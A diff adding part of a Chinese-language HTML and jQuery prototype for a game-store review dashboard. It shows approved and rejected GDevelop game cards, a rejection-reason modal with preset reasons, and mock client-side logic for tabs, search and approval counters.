+              <span class="inline-flex items-center px-2 py-0.5 rounded-sm text-xs font-medium border border-outline-variant/40 text-on-surface-variant">GDevelop</span>
+            </div>
+            <div class="mt-1.5 flex flex-wrap items-center gap-x-4 gap-y-1 text-xs text-on-surface-variant">
+              <span class="inline-flex items-center gap-1"><i data-lucide="user" class="w-3 h-3"></i>钢铁洪流</span>
+              <span class="inline-flex items-center gap-1"><i data-lucide="clock" class="w-3 h-3"></i>上架于 2025-06-07</span>
+              <span class="inline-flex items-center gap-1"><i data-lucide="package" class="w-3 h-3"></i>包体 22.5MB</span>
+            </div>
+            <div class="mt-2">
+              <span class="inline-flex items-center gap-1 px-2 py-0.5 rounded-sm text-xs font-medium bg-success/15 text-success"><i data-lucide="check-circle" class="w-3 h-3"></i>已上架</span>
+            </div>
+          </div>
+        </article>
+
+        <!-- 列表-已通过4：节奏方块（作者：音游人） -->
+        <article class="review-card rounded-lg bg-surface border border-outline-variant/20 p-4 flex flex-wrap items-center gap-4" data-name="节奏方块" data-author="音游人">
+          <img src="https://picsum.photos/seed/rhythm-block/280/160" alt="音乐节奏类游戏节奏方块封面截图"
+               data-category="游戏娱乐" class="w-28 aspect-video rounded-md object-cover bg-surface-container shrink-0" />
+          <div class="flex-1 min-w-[13rem]">
+            <div class="flex items-center gap-2 flex-wrap">
+              <h3 class="text-base font-semibold text-on-surface">节奏方块</h3>
+              <span class="inline-flex items-center px-2 py-0.5 rounded-sm text-xs font-medium border border-outline-variant/40 text-on-surface-variant">GDevelop</span>
+            </div>
+            <div class="mt-1.5 flex flex-wrap items-center gap-x-4 gap-y-1 text-xs text-on-surface-variant">
+              <span class="inline-flex items-center gap-1"><i data-lucide="user" class="w-3 h-3"></i>音游人</span>
+              <span class="inline-flex items-center gap-1"><i data-lucide="clock" class="w-3 h-3"></i>上架于 2025-06-05</span>
+              <span class="inline-flex items-center gap-1"><i data-lucide="package" class="w-3 h-3"></i>包体 9.1MB</span>
+            </div>
+            <div class="mt-2">
+              <span class="inline-flex items-center gap-1 px-2 py-0.5 rounded-sm text-xs font-medium bg-success/15 text-success"><i data-lucide="check-circle" class="w-3 h-3"></i>已上架</span>
+            </div>
+          </div>
+        </article>
+      </div>
+
+      <!-- 面板：已拒绝（mock：已拒绝 1 条） -->
+      <div id="panel-rejected" class="hidden space-y-3">
+
+        <!-- 列表-已拒绝1：魔法学院大冒险（作者：见习法师，理由：简介不符） -->
+        <article class="review-card rounded-lg bg-surface border border-outline-variant/20 p-4 flex flex-wrap items-start gap-4" data-name="魔法学院大冒险" data-author="见习法师">
+          <img src="https://picsum.photos/seed/magic-academy/280/160" alt="魔法学院题材冒险游戏封面截图"
+               data-category="游戏娱乐" class="w-28 aspect-video rounded-md object-cover bg-surface-container shrink-0" />
+          <div class="flex-1 min-w-[13rem]">
+            <div class="flex items-center gap-2 flex-wrap">
+              <h3 class="text-base font-semibold text-on-surface">魔法学院大冒险</h3>
+              <span class="inline-flex items-center px-2 py-0.5 rounded-sm text-xs font-medium border border-outline-variant/40 text-on-surface-variant">GDevelop</span>
+            </div>
+            <div class="mt-1.5 flex flex-wrap items-center gap-x-4 gap-y-1 text-xs text-on-surface-variant">
+              <span class="inline-flex items-center gap-1"><i data-lucide="user" class="w-3 h-3"></i>见习法师</span>
+              <span class="inline-flex items-center gap-1"><i data-lucide="clock" class="w-3 h-3"></i>拒绝于 2025-06-11</span>
+              <span class="inline-flex items-center gap-1"><i data-lucide="package" class="w-3 h-3"></i>包体 11.3MB</span>
+            </div>
+            <div class="mt-2">
+              <span class="inline-flex items-center gap-1 px-2 py-0.5 rounded-sm text-xs font-medium bg-error/15 text-error"><i data-lucide="x-circle" class="w-3 h-3"></i>已拒绝</span>
+            </div>
+            <!-- 拒绝理由回显 -->
+            <div class="mt-2 rounded-md bg-error/10 px-3 py-2 text-xs text-on-surface-variant">
+              <span class="font-medium text-error">拒绝理由：</span>简介不符——简介宣称的多人对战功能实际未实现
+            </div>
+          </div>
+        </article>
+      </div>
+    </section>
+
+        <!-- ===== 拒绝上架弹窗：点击行卡「拒绝」按钮后打开（默认隐藏） ===== -->
+    <div id="modal-reject" class="hidden fixed inset-0 bg-black/60 z-50 flex items-center justify-center p-4">
+      <div class="bg-surface rounded-xl shadow-dialog max-w-md w-full p-6">
+        <!-- 标题区 -->
+        <div class="flex items-start justify-between gap-3">
+          <div>
+            <h3 class="text-lg font-bold text-on-surface">拒绝上架</h3>
+            <p class="text-xs text-on-surface-variant mt-1">拒绝后游戏将退回作者，可修改后重新提交</p>
+          </div>
+          <button id="btn-modal-close" class="w-8 h-8 rounded-md bg-surface-container flex items-center justify-center text-on-surface-variant hover:text-on-surface transition-colors shrink-0" aria-label="关闭弹窗">
+            <i data-lucide="x" class="w-4 h-4"></i>
+          </button>
+        </div>
+        <!-- 理由输入 -->
+        <div class="mt-4">
+          <label for="input-reject-reason" class="block text-sm font-medium text-on-surface mb-1.5">拒绝理由</label>
+          <textarea id="input-reject-reason" rows="3" placeholder="请填写拒绝理由，将展示给作者"
+                    class="w-full bg-surface-container border-none rounded-md px-3 py-2 text-sm text-on-surface placeholder:text-on-surface-variant/50 focus:outline-none focus:ring-2 focus:ring-primary/30 transition-colors resize-none"></textarea>
+        </div>
+        <!-- 快捷理由 chips：点击填入上方输入框 -->
+        <div id="chip-reason-group" class="mt-3 flex flex-wrap gap-2">
+          <button class="chip-reason px-3 py-1.5 rounded-full bg-surface-container text-xs text-on-surface-variant hover:bg-surface-container-high hover:text-on-surface transition-colors">外链请求</button>
+          <button class="chip-reason px-3 py-1.5 rounded-full bg-surface-container text-xs text-on-surface-variant hover:bg-surface-container-high hover:text-on-surface transition-colors">含违禁内容</button>
+          <button class="chip-reason px-3 py-1.5 rounded-full bg-surface-container text-xs text-on-surface-variant hover:bg-surface-container-high hover:text-on-surface transition-colors">简介不符</button>
+          <button class="chip-reason px-3 py-1.5 rounded-full bg-surface-container text-xs text-on-surface-variant hover:bg-surface-container-high hover:text-on-surface transition-colors">抄袭素材</button>
+        </div>
+        <!-- 底部操作 -->
+        <div class="mt-5 flex justify-end gap-2">
+          <button id="btn-modal-cancel" class="bg-surface-container text-on-surface px-4 py-2 rounded-md text-sm font-medium hover:bg-surface-container-high active:scale-[0.98] transition-all">取消</button>
+          <button id="btn-modal-confirm" class="bg-error text-white px-4 py-2 rounded-md text-sm font-medium hover:opacity-90 active:scale-[0.98] transition-all inline-flex items-center gap-1.5">
+            <i data-lucide="x-circle" class="w-3.5 h-3.5"></i>确认拒绝
+          </button>
+        </div>
+      </div>
+    </div>
+
+    <!-- @main-content:end -->
+  </main>
+
+  <script>
+    // 移动端抽屉菜单开合
+    $(function () {
+      $('#btn-mobile-nav').on('click', function () {
+        $('#nav-mobile-drawer').toggleClass('hidden');
+      });
+      $('#nav-mobile-drawer a').on('click', function () {
+        $('#nav-mobile-drawer').addClass('hidden');
+      });
+    });
+  </script>
+  <script>
+        // ====== 审核中心交互（jQuery，全部为原型 mock 逻辑） ======
+    $(function () {
+      // ---------- Mock 计数：与顶部统计卡 / Tab 徽标联动 ----------
+      var statPending = 3;      // 待审核数
+      var statTodayPass = 5;    // 今日通过数
+      var statTodayReject = 1;  // 今日拒绝数
+      var statLive = 42;        // 已上架游戏总数
+      var statApproved = 42;    // 已通过 Tab 计数
+      var statRejected = 1;     // 已拒绝 Tab 计数
+
+      // 刷新所有计数展示，并检查待审队列是否清空
+      function refreshCounts() {
+        $('#stat-pending-num').text(statPending);
+        $('#stat-today-pass-num').text(statTodayPass);
+        $('#stat-today-reject-num').text(statTodayReject);
+        $('#stat-live-num').text(statLive);
+        $('#tab-pending-num').text(statPending);
+        $('#tab-approved-num').text(statApproved);
+        $('#tab-rejected-num').text(statRejected);
+        // 待审面板可见且行卡全部处理完后，展示空态提示
+        if (!$('#panel-pending').hasClass('hidden')) {
+          var visibleCount = 0;
+          $('#panel-pending .review-card').each(function () {
+            if ($(this).is(':visible')) visibleCount++;
+          });
+          $('#panel-pending-empty').toggleClass('hidden', visibleCount > 0);
+        }
+      }
+
+      // ---------- 1. Tab 切换：待审核 / 已通过 / 已拒绝 ----------
+      $('#tabs-review').on('click', '.tab-btn', function () {
+        // 所有 tab 恢复为未选中灰色样式
+        $('#tabs-review .tab-btn').removeClass('text-primary bg-primary/10').addClass('text-on-surface-variant');
+        // 当前 tab 置为选中态
+        $(this).removeClass('text-on-surface-variant').addClass('text-primary bg-primary/10');
+        // 切换对应列表面板显隐
+        $('#panel-pending, #panel-approved, #panel-rejected').addClass('hidden');
+        $('#' + $(this).data('panel')).removeClass('hidden');
+        refreshCounts();
+      });
+
+      // ---------- 2. 搜索过滤：按游戏名 / 作者实时过滤行卡 ----------
+      $('#input-search').on('input', function () {
+        var kw = String($(this).val() || '').trim().toLowerCase();
+        $('.review-card').each(function () {
+          var name = String($(this).data('name') || '').toLowerCase();
+          var author = String($(this).data('author') || '').toLowerCase();
+          var hit = !kw || name.indexOf(kw) > -1 || author.indexOf(kw) > -1;
+          $(this).toggleClass('hidden', !hit);
+        });
+        refreshCounts();
+      });
+
+      // ---------- 3. 展开 / 收起详情面板（chevron 箭头旋转指示方向） ----------
+      $('#panel-pending').on('click', '.btn-expand', function () {
+        $(this).closest('.review-card').find('.review-detail').toggleClass('hidden');
+        $(this).find('svg').first().toggleClass('rotate-180 transition-transform');
+      });
+
+      // ---------- 4. 通过上架（mock） ----------
+      // 通过后：行卡安检徽章变为 success「已通过 · 已上架」，统计与 Tab 计数联动
+      function approveCard(cardId) {
+        $('#badge-status-' + cardId)
+          .attr('class', 'badge-status inline-flex items-center gap-1 px-2 py-0.5 rounded-sm text-xs font-medium bg-success/15 text-success')
+          .html('<i data-lucide="check-circle" class="w-3 h-3"></i>已通过 · 已上架');
+        lucide.createIcons(); // 重新渲染新插入的图标
+        statPending = Math.max(0, statPending - 1);
+        statApproved++;
+        statTodayPass++;
+        statLive++;
+        refreshCounts();
+      }
+      $('#btn-pass-1').on('click', function () { approveCard(1); });
+      $('#btn-pass-2').on('click', function () { approveCard(2); }); // 条 2 的「仍要通过」按钮，同样走通过流程
+      $('#btn-pass-3').on('click', function () { approveCard(3); });
+
+      // ---------- 5. 拒绝弹窗 ----------
+      var currentRejectId = null; // 当前正在拒绝的行卡 id
+
+      // 打开弹窗：记录目标行卡并清空上次输入
+      function openRejectModal(cardId) {
+        currentRejectId = cardId;
+        $('#input-reject-reason').val('');
+        $('#modal-reject').removeClass('hidden');
+      }
+      // 关闭弹窗
+      function closeRejectModal() {
+        $('#modal-reject').addClass('hidden');
+        currentRejectId = null;
+      }
+
+      $('#btn-reject-1').on('click', function () { openRejectModal(1); });
+      $('#btn-reject-2').on('click', function () { openRejectModal(2); });
+      $('#btn-reject-3').on('click', function () { openRejectModal(3); });
+
+      // 取消 / 右上角关闭按钮
+      $('#btn-modal-cancel').on('click', closeRejectModal);
+      $('#btn-modal-close').on('click', closeRejectModal);
+      // 点击遮罩空白处关闭弹窗
+      $('#modal-reject').on('click', function (e) {
+        if (e.target === this) closeRejectModal();
+      });
+
+      // 快捷理由 chip：点击后填入 textarea
+      $('#chip-reason-group').on('click', '.chip-reason', function () {
+        $('#input-reject-reason').val($(this).text().trim());
+      });
+
+      // 确认拒绝（mock）：行卡徽章变 error「已拒绝」→ 从待审列表淡出 → 计数联动
+      $('#btn-modal-confirm').on('click', function () {
+        if (currentRejectId === null) return;
+        var cardId = currentRejectId;
+        // 原型阶段：理由为空也允许演示；真实实现应校验必填并阻止提交
+        var reason = $('#input-reject-reason').val().trim();
+        console.log('拒绝上架 game-card=' + cardId + '，理由：' + (reason || '（未填写，演示放行）'));
+
+        $('#badge-status-' + cardId)
+          .attr('class', 'badge-status inline-flex items-center gap-1 px-2 py-0.5 rounded-sm text-xs font-medium bg-error/15 text-error')
+          .html('<i data-lucide="x-circle" class="w-3 h-3"></i>已拒绝');
+        lucide.createIcons();
+
+        statPending = Math.max(0, statPending - 1);
+        statRejected++;
+        statTodayReject++;
+        refreshCounts();
+        closeRejectModal();
+
+        // 该行卡从待审列表淡出（mock，真实实现应调用审核接口成功后再移除节点）
+        $('#review-card-' + cardId).fadeOut(400);
+      });
+    });
+  </script>
+  <script>lucide.createIcons();</script>
+</body>
+
+</html>
